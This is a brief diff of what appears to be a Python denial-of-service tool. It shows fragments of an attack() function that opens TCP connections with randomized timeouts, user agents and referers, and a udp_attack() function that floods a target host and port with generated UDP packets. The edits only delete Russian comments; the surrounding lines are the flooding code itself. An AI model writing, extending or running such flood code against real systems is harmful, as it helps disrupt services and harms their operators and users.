@@ -30,7 +30,6 @@ def attack():
             s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
             s.settimeout(random.uniform(3.0, 6.0))
 
-            # Случайные заголовки
             user_agent = random.choice(user_agents)
             referer = random.choice(referers)
 
@@ -58,7 +57,7 @@ def udp_attack():
             data = generate_packet()
             sock.sendto(data, (target, port))
 
-            sock.setsockopt(socket.IPPROTO_IP, socket.IP_TOS, 0x18)  # Приоритет пакета
+            sock.setsockopt(socket.IPPROTO_IP, socket.IP_TOS, 0x18)
             sock.close()
         except Exception:
             pass
